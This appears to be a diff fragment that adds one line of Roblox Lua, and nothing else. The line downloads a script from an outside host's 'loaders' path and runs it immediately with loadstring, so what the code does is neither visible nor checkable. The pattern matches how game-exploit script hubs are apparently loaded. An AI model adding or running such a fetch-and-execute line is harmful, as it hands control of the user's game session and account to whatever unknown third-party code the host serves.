@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.elysium-on.top/files/v4/loaders/dab6294566cdfa5fe6c5a90b7396bae4c8.lua"))()
